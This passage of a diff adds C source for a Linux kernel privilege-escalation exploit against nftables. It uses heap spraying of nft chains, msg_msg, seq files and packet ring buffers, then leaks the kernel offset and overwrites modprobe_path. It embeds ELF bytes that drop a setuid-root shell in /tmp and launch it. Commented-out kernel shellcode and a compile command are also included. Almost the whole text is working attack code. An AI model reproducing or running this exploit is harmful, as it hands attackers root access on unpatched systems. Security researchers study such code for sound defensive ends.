+  batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+
+  nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_NEWCHAIN, NFPROTO_IPV4,
+    NLM_F_APPEND | NLM_F_CREATE | NLM_F_ACK, seq++);
+  nftnl_chain_nlmsg_build_payload(nlh, chain);
+  nftnl_chain_free(chain);
+  mnl_nlmsg_batch_next(batch);
+
+  nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+      mnl_nlmsg_batch_size(batch)) < 0)
+    die("mnl_socket_sendto");
+
+  mnl_nlmsg_batch_stop(batch);
+
+  int ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  if (ret == -1)
+    die("mnl_socket_recvfrom");
+
+  ret = mnl_cb_run(buf, ret, 0, mnl_socket_get_portid(nl), NULL, NULL);
+  if (ret < 0)
+    die("mnl_cb_run");
+
+  mnl_socket_close(nl);
+}
+
+void free_chain(char * name) {
+  struct mnl_socket * nl;
+  char buf[MNL_SOCKET_BUFFER_SIZE];
+  struct nlmsghdr * nlh;
+  struct mnl_nlmsg_batch * batch;
+  int seq;
+  nl = mnl_socket_open(NETLINK_NETFILTER);
+  if (nl == NULL)
+    die("mnl_socket_open");
+
+  if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+    die("mnl_socket_bind");
+
+  seq = time(NULL);
+
+  struct nftnl_set * chain = nftnl_chain_alloc();
+
+  nftnl_chain_set_str(chain, NFTNL_CHAIN_TABLE, "table");
+  nftnl_chain_set_str(chain, NFTNL_CHAIN_NAME, name);
+
+  batch = mnl_nlmsg_batch_start(buf, sizeof(buf));
+
+  nftnl_batch_begin(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  nlh = nftnl_set_nlmsg_build_hdr(mnl_nlmsg_batch_current(batch),
+    NFT_MSG_DELCHAIN, NFPROTO_IPV4,
+    NLM_F_ACK, seq++);
+  nftnl_chain_nlmsg_build_payload(nlh, chain);
+  nftnl_chain_free(chain);
+  mnl_nlmsg_batch_next(batch);
+
+  nftnl_batch_end(mnl_nlmsg_batch_current(batch), seq++);
+  mnl_nlmsg_batch_next(batch);
+
+  if (mnl_socket_sendto(nl, mnl_nlmsg_batch_head(batch),
+      mnl_nlmsg_batch_size(batch)) < 0)
+    die("mnl_socket_sendto");
+
+  mnl_nlmsg_batch_stop(batch);
+
+  int ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  if (ret == -1)
+    die("mnl_socket_recvfrom");
+
+  ret = mnl_cb_run(buf, ret, 0, mnl_socket_get_portid(nl), NULL, NULL);
+  if (ret < 0)
+    die("mnl_cb_run");
+
+  mnl_socket_close(nl);
+}
+
+bool found_victim = false;
+
+static int table_cb(const struct nlmsghdr * nlh, void * data) {
+  struct nftnl_chain * t;
+  char buf[4096];
+  uint32_t * type = data;
+
+  t = nftnl_chain_alloc();
+  if (t == NULL)
+    die("OOM");
+
+  if (nftnl_chain_nlmsg_parse(nlh, t) < 0)
+    die("nftnl_chain_nlmsg_parse");
+
+  uint32_t len;
+  uint64_t * db = nftnl_chain_get_data(t, NFTNL_CHAIN_USERDATA, & len);
+
+  qword_dump(db, len);
+  if (leak && !found_victim) {
+    char buf[255] = {
+      0
+    };
+    if (memcpy(buf, db, len)) {
+      found_victim = true;
+    }
+  } else if (db[0]) {
+    logs("Leak single_start: 0x%016llx", db[0]);
+    kernel_offset = db[0] - single_start;
+    logs("Kernel offset: 0x%016llx", kernel_offset);
+    leak = true;
+  }
+
+  nftnl_chain_free(t);
+  return MNL_CB_OK;
+}
+
+int read_chain(char * name) {
+  struct mnl_socket * nl;
+  char buf[MNL_SOCKET_BUFFER_SIZE];
+  struct nlmsghdr * nlh;
+  uint32_t portid, seq, type = NFTNL_OUTPUT_DEFAULT;
+  struct nftnl_chain * t = nftnl_chain_alloc();
+  int ret, family;
+
+  seq = time(NULL);
+
+  logd("read_chain: %s", name);
+
+  nlh = nftnl_nlmsg_build_hdr(buf, NFT_MSG_GETCHAIN, NFPROTO_IPV4,
+    NLM_F_ACK, seq);
+  nftnl_chain_set_str(t, NFTNL_CHAIN_TABLE, "table");
+  nftnl_chain_set_str(t, NFTNL_CHAIN_NAME, name);
+  nftnl_chain_nlmsg_build_payload(nlh, t);
+  nftnl_chain_free(t);
+
+  nl = mnl_socket_open(NETLINK_NETFILTER);
+  if (nl == NULL)
+    die("mnl_socket_open");
+
+  if (mnl_socket_bind(nl, 0, MNL_SOCKET_AUTOPID) < 0)
+    die("mnl_socket_bind");
+
+  portid = mnl_socket_get_portid(nl);
+
+  if (mnl_socket_sendto(nl, nlh, nlh -> nlmsg_len) < 0)
+    die("mnl_socket_send");
+
+  ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  while (ret > 0) {
+    ret = mnl_cb_run(buf, ret, seq, portid, table_cb, & type);
+    if (ret <= 0)
+      break;
+    ret = mnl_socket_recvfrom(nl, buf, sizeof(buf));
+  }
+  if (ret == -1)
+    die("error");
+  mnl_socket_close(nl);
+
+  return 0;
+}
+
+#define CHAIN_FIRST_SPRAY_NUM 0x40
+#define CHAIN_SECOND_SPRAY_NUM 0x200
+#define CHAIN_THIRD_SPRAY_NUM 0x100
+
+#define CHAIN_RELEASE_INTERNAL 0x40
+#define CHAIN_RELEASE_START 0x20
+#define CHAIN_RELEASE_END 0x180
+
+int victim_chain_idx = -1;
+
+void first_spray_chain() { // for leak
+  char name[16];
+  for (int i = 0; i < CHAIN_FIRST_SPRAY_NUM; i++) {
+    memset(name, 0, 16);
+    sprintf(name, "chain%d", i);
+    alloc_chain(name);
+  }
+}
+
+void second_spray_chain() {
+  char name[32];
+  for (int i = 0; i < CHAIN_SECOND_SPRAY_NUM; i++) {
+    memset(name, 0, 32);
+    sprintf(name, "chain_second%d", i);
+    alloc_chain(name);
+  }
+}
+
+void third_spray_chain() {
+  char name[32];
+  for (int i = 0; i < CHAIN_THIRD_SPRAY_NUM; i++) {
+    memset(name, 0, 32);
+    sprintf(name, "chain_third%d", i);
+    alloc_chain(name);
+  }
+}
+
+void find_victim_chain() {
+  char name[32];
+  for (int i = 0; i < CHAIN_THIRD_SPRAY_NUM; i++) {
+    if (found_victim) continue;
+    memset(name, 0, 32);
+    sprintf(name, "chain_third%d", i);
+    read_chain(name);
+    if (found_victim) {
+      victim_chain_idx = i;
+      logs("Victim chain index: %d", victim_chain_idx);
+      break;
+    }
+  }
+}
+
+void clean_up_first_spray_chain() {
+  char name[16];
+  for (int i = 0; i < CHAIN_FIRST_SPRAY_NUM; i++) {
+    memset(name, 0, 16);
+    sprintf(name, "chain%d", i);
+    free_chain(name);
+  }
+}
+
+void dump_all_chain() {
+  char name[16];
+  for (int i = 0; i < CHAIN_FIRST_SPRAY_NUM; i++) {
+    if (leak) continue;
+    memset(name, 0, 16);
+    sprintf(name, "chain%d", i);
+    read_chain(name);
+    if (leak) {
+      victim_chain_idx = i;
+      logs("Victim chain index: %d", victim_chain_idx);
+      break;
+    }
+  }
+}
+
+void free_some_of_chain() {
+  for (int i = CHAIN_RELEASE_START; i < CHAIN_RELEASE_END; i += CHAIN_RELEASE_INTERNAL) {
+    char name[32];
+    memset(name, 0, 32);
+    sprintf(name, "chain_second%d", i);
+    free_chain(name);
+  }
+}
+
+void clean_up_all_chain() {
+  char name[32];
+  for (int i = 0; i < CHAIN_THIRD_SPRAY_NUM; i++) {
+    memset(name, 0, 32);
+    sprintf(name, "chain_third%d", i);
+    logd("Freeing chain: %s/%d", name, CHAIN_THIRD_SPRAY_NUM);
+    free_chain(name);
+  }
+  for (int i = 0; i < CHAIN_SECOND_SPRAY_NUM; i++) {
+    if (i >= CHAIN_RELEASE_START && ((i - CHAIN_RELEASE_START) % CHAIN_RELEASE_INTERNAL == 0) && i < CHAIN_RELEASE_END) continue;
+    memset(name, 0, 32);
+    sprintf(name, "chain_second%d", i);
+    logd("Freeing chain: %s/%d", name, CHAIN_SECOND_SPRAY_NUM);
+    free_chain(name);
+  }
+}
+
+/*------------------------------------nft_chain utils ends-----------------------------------------*/
+
+/*------------------------------------seq file utils starts----------------------------------------------------*/
+
+#define SEQ_SPRAY_NUM 0x100
+int seq_file_fd[SEQ_SPRAY_NUM];
+
+void spray_seq_file() {
+  for (int i = 0; i < SEQ_SPRAY_NUM; i++) {
+    seq_file_fd[i] = open("/proc/self/stat", O_RDONLY);
+    if (seq_file_fd[i] < 0)
+      loge("Failed to open %lld seq file", i);
+    return;
+  }
+}
+
+void clean_up_seq_file() {
+  for (int i = 0; i < SEQ_SPRAY_NUM; i++) {
+    close(seq_file_fd[i]);
+  }
+}
+
+/*------------------------------------seq file utils ends---------------------------------------------------------*/
+
+/*----------------------------------msg_msg utils starts-----------------------------------------*/
+#define MSG_SPRAY_NUM 0x30
+int msg_queues[MSG_SPRAY_NUM];
+
+void create_msg_queue() {
+  logd("Creating message queue...");
+  for (int i = 0; i < MSG_SPRAY_NUM; i++) {
+    msg_queues[i] = msgget(IPC_PRIVATE, IPC_CREAT | 0666);
+    if (msg_queues[i] < 0)
+      loge("[-] Failed to get message queue");
+  }
+}
+
+uint64_t arg[MSG_SPRAY_NUM];
+
+void spray_msg_handler(void * arg) {
+  struct msgbuf * msgbuf;
+
+  uint64_t current_idx = * (uint64_t * ) arg;
+
+  msgbuf = (struct msgbuf * )(0x1337000 + 32);
+
+  msgbuf -> mtype = 0x41; // msgtyp
+  if (msgsnd(msg_queues[current_idx], msgbuf, 4248, 0) < 0)
+    loge("[-] Failed to send message");
+}
+
+void spray_msg() {
+  char * buf;
+
+  system("touch /tmp/foo.txt");
+
+  fuse_fd = open("/tmp/foo/slavin", O_RDWR);
+  if (fuse_fd < 0)
+    die("Failed to open file: /tmp/foo/slavin");
+
+  if ((uint64_t) mmap((void * ) 0x1338000, 0x1000, PROT_WRITE | PROT_READ, MAP_FIXED | MAP_SHARED, fuse_fd, 0) != 0x1338000)
+    die("[-] Failed to mmap fuse_page!");
+  if ((uint64_t) mmap((void * ) 0x1337000, 0x1000, PROT_WRITE | PROT_READ, MAP_ANONYMOUS | MAP_SHARED, -1, 0) != 0x1337000)
+    die("[-] Failed to mmap buf_page!");
+
+  memset((void * ) 0x1337000, 0, 0x1000);
+  *(uint64_t * )(0x1338000 - 8) = 0xdeadbeef;
+
+  pthread_t threads[MSG_SPRAY_NUM];
+
+  for (int i = 0; i < MSG_SPRAY_NUM; i++) {
+    arg[i] = i;
+    pthread_create( & threads[i], NULL, (void * ) spray_msg_handler, & arg[i]);
+  }
+
+  sleep(1);
+}
+
+/*-----------------------------------msg_msg utils ends---------------------------------------*/
+
+/*-----------------------------------pg_vec utils starts---------------------------------------------*/
+
+struct tpacket_req3 {
+  unsigned int tp_block_size; /* Minimal size of contiguous block */
+  unsigned int tp_block_nr; /* Number of blocks */
+  unsigned int tp_frame_size; /* Size of frame */
+  unsigned int tp_frame_nr; /* Total number of frames */
+  unsigned int tp_retire_blk_tov; /* timeout in msecs */
+  unsigned int tp_sizeof_priv; /* offset to private data area */
+  unsigned int tp_feature_req_word;
+};
+
+void packet_socket_rx_ring_init(int s, unsigned int block_size,
+  unsigned int frame_size, unsigned int block_nr,
+  unsigned int sizeof_priv, unsigned int timeout) {
+  int v = 2;
+  int rv = setsockopt(s, SOL_PACKET, 10, & v, sizeof(v));
+  if (rv < 0) {
+    die("setsockopt(PACKET_VERSION): %m");
+  }
+
+  struct tpacket_req3 req;
+  memset( & req, 0, sizeof(req));
+  req.tp_block_size = block_size;
+  req.tp_frame_size = frame_size;
+  req.tp_block_nr = block_nr;
+  req.tp_frame_nr = (block_size * block_nr) / frame_size;
+  req.tp_retire_blk_tov = timeout;
+  req.tp_sizeof_priv = sizeof_priv;
+  req.tp_feature_req_word = 0;
+
+  rv = setsockopt(s, SOL_PACKET, 5, & req, sizeof(req));
+  if (rv < 0) {
+    die("setsockopt(PACKET_RX_RING): %m");
+  }
+}
+
+struct sockaddr_ll {
+  unsigned short sll_family;
+  unsigned short sll_protocol;
+  int sll_ifindex;
+  unsigned short sll_hatype;
+  unsigned char sll_pkttype;
+  unsigned char sll_halen;
+  unsigned char sll_addr[8];
+};
+
+int packet_socket_setup(unsigned int block_size, unsigned int frame_size,
+  unsigned int block_nr, unsigned int sizeof_priv, int timeout) {
+  int s = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
+  if (s < 0) {
+    die("socket(AF_PACKET): %m");
+  }
+
+  packet_socket_rx_ring_init(s, block_size, frame_size, block_nr,
+    sizeof_priv, timeout);
+
+  struct sockaddr_ll sa;
+  memset( & sa, 0, sizeof(sa));
+  sa.sll_family = PF_PACKET;
+  sa.sll_protocol = htons(ETH_P_ALL);
+  sa.sll_ifindex = if_nametoindex("lo");
+  sa.sll_hatype = 0;
+  sa.sll_pkttype = 0;
+  sa.sll_halen = 0;
+
+  int rv = bind(s, (struct sockaddr * ) & sa, sizeof(sa));
+  if (rv < 0) {
+    die("bind(AF_PACKET): %m");
+  }
+
+  return s;
+}
+
+int pagealloc_pad(int count, int size) {
+  return packet_socket_setup(size, 2048, count, 0, 100);
+}
+
+#define KMALLOC256_PAGE_CNT((200) / 8)
+#define PACKET_FENGSHUI_CNT(0x100)
+#define PACKET_SPRAY_CNT 0x380
+#define PACKET_FREE_HOLE_STEP(0x20)
+int packet_fds[PACKET_SPRAY_CNT] = {
+  0
+};
+int fengshui_fds[PACKET_FENGSHUI_CNT] = {
+  0
+};
+
+void spray_pg_vec() {
+  logd("spraying pg_vec in kmalloc-256 ...");
+  memset(packet_fds, 0, sizeof(packet_fds));
+  for (int i = 0; i < PACKET_SPRAY_CNT; i++) {
+    logd("spray %d/%d", i, PACKET_SPRAY_CNT);
+    packet_fds[i] = pagealloc_pad(KMALLOC256_PAGE_CNT, 0x1000);
+  }
+}
+
+/* This exp uses modpribe_path, but with arbitrary write primitive and leaked 
+    single_start address, you can patch the kernel text to shellcode.*/
+
+/* unsigned char shellcode[] = {
+  0x04, 0x00, 0x00, 0x00, 0x20, 0x00, 0x00, 0x00, 0x05, 0x00, 0x00, 0x00,
+  0x47, 0x4e, 0x55, 0x00, 0x02, 0x00, 0x01, 0xc0, 0x04, 0x00, 0x00, 0x00,
+  0x01, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x01, 0x00, 0x01, 0xc0,
+  0x04, 0x00, 0x00, 0x00, 0x09, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+  0x48, 0x8d, 0x3d, 0x00, 0x10, 0x00, 0x00, 0xeb, 0x00, 0x48, 0x83, 0xec,
+  0x68, 0xb8, 0x00, 0x00, 0x00, 0x02, 0x48, 0x8d, 0x0d, 0xd9, 0x00, 0x00,
+  0x00, 0x48, 0x89, 0xfa, 0x48, 0x8d, 0x34, 0x07, 0x48, 0x83, 0xc6, 0xec,
+  0x48, 0x39, 0xf2, 0x0f, 0x87, 0xbe, 0x00, 0x00, 0x00, 0x45, 0x31, 0xc0,
+  0x49, 0x83, 0xf8, 0x14, 0x74, 0x14, 0x46, 0x8a, 0x0c, 0x02, 0x45, 0x3a,
+  0x0c, 0x08, 0x75, 0x05, 0x49, 0xff, 0xc0, 0xeb, 0xeb, 0x48, 0xff, 0xc2,
+  0xeb, 0xda, 0x48, 0x85, 0xd2, 0x0f, 0x84, 0x98, 0x00, 0x00, 0x00, 0x48,
+  0x01, 0xf8, 0x48, 0x83, 0xe7, 0xfc, 0x48, 0x39, 0xc7, 0x73, 0x10, 0x8b,
+  0x37, 0x48, 0x01, 0xfe, 0x48, 0x39, 0xd6, 0x74, 0x12, 0x48, 0x83, 0xc7,
+  0x04, 0xeb, 0xeb, 0x48, 0x83, 0xc2, 0x14, 0x48, 0x29, 0xd0, 0x48, 0x89,
+  0xd7, 0xeb, 0xa1, 0x48, 0x63, 0x47, 0xfc, 0x48, 0x01, 0xf8, 0x48, 0x83,
+  0xc0, 0xfc, 0x48, 0x89, 0xe1, 0xc7, 0x41, 0x03, 0x45, 0x3d, 0x2f, 0x00,
+  0xc7, 0x01, 0x48, 0x4f, 0x4d, 0x45, 0x0f, 0x28, 0x05, 0x80, 0x00, 0x00,
+  0x00, 0x48, 0x8d, 0x74, 0x24, 0x40, 0x0f, 0x29, 0x46, 0x10, 0x0f, 0x28,
+  0x05, 0x60, 0x00, 0x00, 0x00, 0x0f, 0x29, 0x06, 0xc7, 0x46, 0x20, 0x62,
+  0x69, 0x6e, 0x00, 0x48, 0xba, 0x2f, 0x62, 0x69, 0x6e, 0x2f, 0x73, 0x68,
+  0x00, 0x48, 0x8d, 0x7c, 0x24, 0x08, 0x48, 0x89, 0x17, 0x48, 0x8d, 0x54,
+  0x24, 0x20, 0x48, 0x89, 0x0a, 0x48, 0x89, 0x72, 0x08, 0x48, 0x83, 0x62,
+  0x10, 0x00, 0x48, 0x8d, 0x74, 0x24, 0x10, 0x48, 0x89, 0x3e, 0x48, 0x83,
+  0x66, 0x08, 0x00, 0x31, 0xc9, 0xff, 0xd0, 0x31, 0xc0, 0x48, 0x83, 0xc4,
+  0x68, 0xc3, 0x63, 0x61, 0x6c, 0x6c, 0x5f, 0x75, 0x73, 0x65, 0x72, 0x6d,
+  0x6f, 0x64, 0x65, 0x68, 0x65, 0x6c, 0x70, 0x65, 0x72, 0x00, 0x48, 0x4f,
+  0x4d, 0x45, 0x3d, 0x2f, 0x00, 0x50, 0x41, 0x54, 0x52, 0x48, 0x3d, 0x2f,
+  0x73, 0x62, 0x69, 0x6e, 0x3a, 0x2f, 0x75, 0x73, 0x72, 0x2f, 0x73, 0x62,
+  0x69, 0x6e, 0x3a, 0x2f, 0x62, 0x69, 0x6e, 0x3a, 0x2f, 0x75, 0x73, 0x72,
+  0x2f, 0x62, 0x69, 0x6e, 0x00
+};
+
+char old_buf[0x2000];*/
+
+void usma() {
+  logd("usma attack ...");
+  logd("searching edited page ...");
+  char buf[PAGE_SIZE];
+  memset(buf, 0, PAGE_SIZE);
+  for (int i = 0; i < PACKET_SPRAY_CNT; i++) {
+    logd("search %d", i);
+    if (!packet_fds[i]) {
+      continue;
+    }
+
+    char * page = (char * ) mmap(NULL, PAGE_SIZE * KMALLOC256_PAGE_CNT,
+      PROT_READ | PROT_WRITE, MAP_SHARED, packet_fds[i], 0);
+
+    char * target = page + PAGE_SIZE * 2;
+    int j;
+    for (j = 0x30; j < 0x1000; j++) {
+      if (target[j] != 0) {
+        break;
+      }
+    }
+
+    if (j != 0x1000) {
+      logi("found target page!!");
+      // qword_dump(target, 0x1000);
+      /*
+      memset(old_buf, 0x90, 0x1000);
+      memcpy(old_buf + 0x100 - sizeof(shellcode), shellcode, sizeof(shellcode));*/
+      uint64_t target_offset = (kernel_offset + modprobe_path) & 0xfff;
+
+      memcpy( & target[target_offset], "/tmp/hax\x00", 14);
+      qword_dump( & target[target_offset], 0x10);
+
+      logs("triggering modprobe\n");
+      system("/tmp/benign");
+      sleep(1);
+
+      logs("popping shell\n");
+      system("/tmp/sh");
+      break;
+    }
+  }
+}
+
+/*-----------------------------------------------pg_vec utils ends----------------------------------------------------*/
+
+void setup_env() {
+  uid_t uid = getuid();
+  gid_t gid = getgid();
+
+  do_unshare();
+  configure_uid_map(uid, gid);
+  bring_interface_up("lo");
+  create_msg_queue();
+}
+
+int command_fd[2];
+int reply_fd[2];
+char signal;
+
+void child_for_usma() {
+  read(command_fd[0], & signal, 1);
+  spray_pg_vec();
+  write(reply_fd[1], & signal, 1);
+
+  read(command_fd[0], & signal, 1);
+  usma();
+  write(reply_fd[1], & signal, 1);
+}
+
+void leak_address() {
+  logi("first free");
+  first_free();
+  usleep(500000);
+
+  logi("spray 0x%llx chain udata", CHAIN_FIRST_SPRAY_NUM);
+  first_spray_chain();
+  usleep(500000);
+
+  logi("second free");
+  second_free();
+  usleep(500000);
+
+  logi("spray 0x%llx seq files", SEQ_SPRAY_NUM);
+  spray_seq_file();
+  usleep(500000);
+
+  logi("try to leak");
+  dump_all_chain();
+}
+
+void leak_clean_up() {
+  logi("clean up chain");
+  clean_up_first_spray_chain();
+  usleep(500000);
+}
+
+void pwn() {
+  pipe(command_fd);
+  pipe(reply_fd);
+
+  char release_msg_signal[MSG_SPRAY_NUM];
+
+  if (!fork()) {
+    child_for_usma();
+    return;
+  }
+
+  logi("spray 0x%llx chain", CHAIN_SECOND_SPRAY_NUM);
+  second_spray_chain();
+  usleep(500000);
+
+  logi("free some of chain");
+  free_some_of_chain();
+  usleep(500000);
+
+  logi("first free");
+  first_free();
+  usleep(500000);
+
+  logi("third spray chain");
+  third_spray_chain();
+  usleep(500000);
+
+  logi("second free");
+  second_free();
+  usleep(500000);
+
+  logi("find victim chain");
+  find_victim_chain();
+  usleep(500000);
+
+  logi("spray msg");
+  spray_msg();
+  usleep(500000);
+
+  logi("read victim chain");
+  char name[32];
+  memset(name, 0, 32);
+  sprintf(name, "chain_third%d", victim_chain_idx);
+  read_chain(name);
+
+  logi("free all chain");
+  clean_up_all_chain();
+  usleep(500000);
+
+  logi("spray pg_vec");
+  write(command_fd[1], & signal, 1);
+  read(reply_fd[0], & signal, 1);
+
+  logi("modify pg_vec");
+  write(fuse_command_pipe[1], & signal, 1);
+  read(fuse_reply_pipe[0], & signal, 1);
+  sleep(2);
+
+  logi("find victim page...");
+  write(command_fd[1], & signal, 1);
+  read(reply_fd[0], & signal, 1);
+}
+
+int setup_modprobe_hax() {
+  // small ELF file matroshka doll that does;
+  //   fd = open("/tmp/sh", O_WRONLY | O_CREAT | O_TRUNC);
+  //   write(fd, elfcode, elfcode_len)
+  //   chmod("/tmp/sh", 04755)
+  //   close(fd);
+  //   exit(0);
+  //
+  // the dropped ELF simply does:
+  //   setuid(0);
+  //   setgid(0);
+  //   execve("/bin/sh", ["/bin/sh", NULL], [NULL]);
+  unsigned char elfcode[] = {
+    0x7f,
+    0x45,
+    0x4c,
+    0x46,
+    0x02,
+    0x01,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x02,
+    0x00,
+    0x3e,
+    0x00,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x78,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x38,
+    0x00,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x05,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x97,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x97,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x10,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x48,
+    0x8d,
+    0x3d,
+    0x56,
+    0x00,
+    0x00,
+    0x00,
+    0x48,
+    0xc7,
+    0xc6,
+    0x41,
+    0x02,
+    0x00,
+    0x00,
+    0x48,
+    0xc7,
+    0xc0,
+    0x02,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x48,
+    0x89,
+    0xc7,
+    0x48,
+    0x8d,
+    0x35,
+    0x44,
+    0x00,
+    0x00,
+    0x00,
+    0x48,
+    0xc7,
+    0xc2,
+    0xba,
+    0x00,
+    0x00,
+    0x00,
+    0x48,
+    0xc7,
+    0xc0,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x48,
+    0xc7,
+    0xc0,
+    0x03,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x48,
+    0x8d,
+    0x3d,
+    0x1c,
+    0x00,
+    0x00,
+    0x00,
+    0x48,
+    0xc7,
+    0xc6,
+    0xed,
+    0x09,
+    0x00,
+    0x00,
+    0x48,
+    0xc7,
+    0xc0,
+    0x5a,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x48,
+    0x31,
+    0xff,
+    0x48,
+    0xc7,
+    0xc0,
+    0x3c,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x2f,
+    0x74,
+    0x6d,
+    0x70,
+    0x2f,
+    0x73,
+    0x68,
+    0x00,
+    0x7f,
+    0x45,
+    0x4c,
+    0x46,
+    0x02,
+    0x01,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x02,
+    0x00,
+    0x3e,
+    0x00,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x78,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x38,
+    0x00,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x01,
+    0x00,
+    0x00,
+    0x00,
+    0x05,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x40,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0xba,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0xba,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x10,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x00,
+    0x48,
+    0x31,
+    0xff,
+    0x48,
+    0xc7,
+    0xc0,
+    0x69,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x48,
+    0x31,
+    0xff,
+    0x48,
+    0xc7,
+    0xc0,
+    0x6a,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x48,
+    0x8d,
+    0x3d,
+    0x1b,
+    0x00,
+    0x00,
+    0x00,
+    0x6a,
+    0x00,
+    0x48,
+    0x89,
+    0xe2,
+    0x57,
+    0x48,
+    0x89,
+    0xe6,
+    0x48,
+    0xc7,
+    0xc0,
+    0x3b,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x48,
+    0xc7,
+    0xc0,
+    0x3c,
+    0x00,
+    0x00,
+    0x00,
+    0x0f,
+    0x05,
+    0x2f,
+    0x62,
+    0x69,
+    0x6e,
+    0x2f,
+    0x73,
+    0x68,
+    0x00
+  };
+
+  FILE * fp;
+
+  fp = fopen("/tmp/benign", "wb");
+  if (fp == NULL)
+    die("fopen");
+
+  if (fwrite("\xff\xff\xff\xff", 4, 1, fp) < 1)
+    die("fwrite");
+  fclose(fp);
+
+  fp = fopen("/tmp/hax", "wb");
+  if (fp == NULL)
+    die("fopen");
+
+  if (fwrite(elfcode, sizeof(elfcode), 1, fp) < 1)
+    die("fwrite");
+  fclose(fp);
+
+  if (chmod("/tmp/benign", 0777) < 0)
+    die("chmod");
+
+  if (chmod("/tmp/hax", 0777) < 0)
+    die("chmod");
+
+  return 0;
+}
+
+int main(int argc, char * argv[]) {
+  setup_modprobe_hax();
+  bind_core(0);
+  setup_env();
+  pipe(fuse_command_pipe);
+  pipe(fuse_reply_pipe);
+
+  leak_address();
+
+  mkdir(MNT_PATH, 0777);
+  fuse_arg[0] = argv[0];
+  if (!fork()) {
+    fuse_main(sizeof(fuse_arg) / sizeof(char * ) - 1, fuse_arg, & fuse_ops, NULL);
+    logw("FUSE shouldn't reach here");
+    sleep(1000000);
+  }
+  sleep(1);
+
+  pwn();
+
+  return 0;
+}
+
+// gcc exp_usma.c -o exp_usma -lnftnl -lmnl -lfuse -pthread -w
+```
